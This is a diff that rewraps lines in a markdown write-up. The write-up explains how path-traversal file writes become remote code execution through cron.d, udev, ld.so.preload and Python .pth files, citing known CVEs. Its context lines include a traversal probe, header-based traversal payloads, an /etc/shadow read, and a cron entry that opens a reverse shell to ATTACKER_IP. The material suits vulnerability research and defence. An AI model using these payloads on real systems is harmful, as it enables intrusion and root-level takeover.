@@ -1,29 +1,38 @@
 # File Write Path Traversal to RCE via OS/Runtime Auto-Load
 
-**CVEs:** CVE-2024-31214, CVE-2024-24809 (GPS/IoT service API), CVE-2024-37032 (AI model server registry), CVE-2023-28458, CVE-2023-28459 (conference scheduling web app)
+**CVEs:** CVE-2024-31214, CVE-2024-24809 (GPS/IoT service API), CVE-2024-37032
+(AI model server registry), CVE-2023-28458, CVE-2023-28459 (conference
+scheduling web app)
 
 ---
 
 ## Overview
 
-Arbitrary file write via traversal → RCE when written to paths OS/runtime auto-loads on startup, hardware events, or process spawn. No code exec needed at write time; OS/interpreter triggers.
+Arbitrary file write via traversal → RCE when written to paths OS/runtime
+auto-loads on startup, hardware events, or process spawn. No code exec needed at
+write time; OS/interpreter triggers.
 
 **Core pattern:**
 
-1. ID file write endpoint deriving destination from attacker input without sanitization
-2. `../` sequences (raw, URL-encoded, embedded in headers/fields) → escape upload dir
+1. ID file write endpoint deriving destination from attacker input without
+   sanitization
+2. `../` sequences (raw, URL-encoded, embedded in headers/fields) → escape
+   upload dir
 3. Write to OS/loader/runtime auto-execute target
 
 ---
 
 ## Indicators of Vulnerability
 
-- Upload/file-serving endpoint with `os.path.join()`, string concat without normalization
-- User values flow into path: filename, Content-Type, manifest digest, URL segment
+- Upload/file-serving endpoint with `os.path.join()`, string concat without
+  normalization
+- User values flow into path: filename, Content-Type, manifest digest, URL
+  segment
 - Service runs as root/SYSTEM
 - No auth or guest/self-registration enabled by default
 
-**Quick probe:** Send `../../../etc/passwd` (or URL-encoded) as filename/path. 200 or error revealing resolved path = traversal.
+**Quick probe:** Send `../../../etc/passwd` (or URL-encoded) as filename/path.
+200 or error revealing resolved path = traversal.
 
 ---
 
@@ -57,7 +66,8 @@ RFC 2231 parameter quoting lets extension embed full path:
 Content-Type: image/png;a="/../../../../../etc/cron.d/backdoor"
 ```
 
-Resolves to `/etc/cron.d/backdoor"`. Many parsers extract verbatim without stripping quote/validating path.
+Resolves to `/etc/cron.d/backdoor"`. Many parsers extract verbatim without
+stripping quote/validating path.
 
 ### Prerequisites
 
@@ -91,7 +101,8 @@ Content-Type: image/png;a="/../../../../../etc/cron.d/revshell"
 * * * * * root /bin/bash -c '/bin/bash -i >& /dev/tcp/ATTACKER_IP/ATTACKER_PORT 0>&1'
 ```
 
-**Note:** Doesn't work on Debian/Ubuntu — crontab filenames can't contain periods or `"`.
+**Note:** Doesn't work on Debian/Ubuntu — crontab filenames can't contain
+periods or `"`.
 
 ### RCE Method B: udev Rule
 
@@ -155,13 +166,15 @@ Content-Type: image/lnk
 **CVE:** CVE-2024-37032 ("Probllama")
 **Affected:** AI model server <0.1.34
 
-`/api/pull` downloads model layers from user registry. Manifest's `digest` constructs path:
+`/api/pull` downloads model layers from user registry. Manifest's `digest`
+constructs path:
 
 ```
 /root/.ollama/models/blobs/<digest>
 ```
 
-No validation → attacker registry returns manifest with `../` in `digest` → arbitrary writes.
+No validation → attacker registry returns manifest with `../` in `digest` →
+arbitrary writes.
 
 ### Step 1: Host Malicious Registry
 
@@ -198,7 +211,9 @@ No auth by default.
 
 ### Step 3: ld.so.preload Poisoning → RCE
 
-After pull: `/root/bad.so` = malicious shared lib; `/etc/ld.so.preload` contains `/root/bad.so`. Dynamic linker loads each lib in preload first — every new process loads `bad.so`. System-wide.
+After pull: `/root/bad.so` = malicious shared lib; `/etc/ld.so.preload` contains
+`/root/bad.so`. Dynamic linker loads each lib in preload first — every new
+process loads `bad.so`. System-wide.
 
 Trigger via any request spawning subprocess:
 
@@ -212,7 +227,9 @@ Content-Type: application/json
 
 ### Bonus: Arbitrary File Read via Manifest Plant
 
-1. Plant manifest at `/root/.ollama/models/manifests/<ATTACKER_IP>/library/manifest/latest` with path-traversal digest (`../../../../../../../etc/shadow`).
+1. Plant manifest at
+   `/root/.ollama/models/manifests/<ATTACKER_IP>/library/manifest/latest` with
+   path-traversal digest (`../../../../../../../etc/shadow`).
 2. Trigger push:
 
    ```http
@@ -287,7 +304,8 @@ def upload_file(request):
 
 ### Step 2: Write .pth to site-packages
 
-Python processes every `.pth` in `site-packages` at startup. Lines beginning `import` execute.
+Python processes every `.pth` in `site-packages` at startup. Lines beginning
+`import` execute.
 
 ```bash
 PAYLOAD_PATH="../../../../../../opt/pretalx/.venv/lib/python3.9/site-packages/rce.pth"
@@ -338,10 +356,18 @@ All three variants **P1/Critical** (RCE typically as root).
 
 ## Key Takeaways
 
-- **`Content-Type` header as traversal vector** (RFC 2231 quoting) frequently missed. Any header/field contributing to filename = traversal candidate.
-- **Even constrained filename control sufficient for RCE** — cron.d, udev, modprobe, LNK tolerate unusual chars.
-- **`ld.so.preload` poisoning = system-wide RCE** — single write → exec on every subsequent process spawn.
-- **Python `.pth` files execute on interpreter startup** — virtualenv discovery via `/proc/self/environ` makes this reliable.
-- **Registry/manifest trust = recurring class** — any tool pulling from user-specified registries + constructing paths from manifest fields without validation = vulnerable.
-- **Default configurations compound impact** — unauth APIs, `0.0.0.0` binding, root execution common defaults.
-- **Read + write CVE chains multiplicative** — read provides recon to make write reliable across deployments.
+- **`Content-Type` header as traversal vector** (RFC 2231 quoting) frequently
+  missed. Any header/field contributing to filename = traversal candidate.
+- **Even constrained filename control sufficient for RCE** — cron.d, udev,
+  modprobe, LNK tolerate unusual chars.
+- **`ld.so.preload` poisoning = system-wide RCE** — single write → exec on every
+  subsequent process spawn.
+- **Python `.pth` files execute on interpreter startup** — virtualenv discovery
+  via `/proc/self/environ` makes this reliable.
+- **Registry/manifest trust = recurring class** — any tool pulling from
+  user-specified registries + constructing paths from manifest fields without
+  validation = vulnerable.
+- **Default configurations compound impact** — unauth APIs, `0.0.0.0` binding,
+  root execution common defaults.
+- **Read + write CVE chains multiplicative** — read provides recon to make write
+  reliable across deployments.
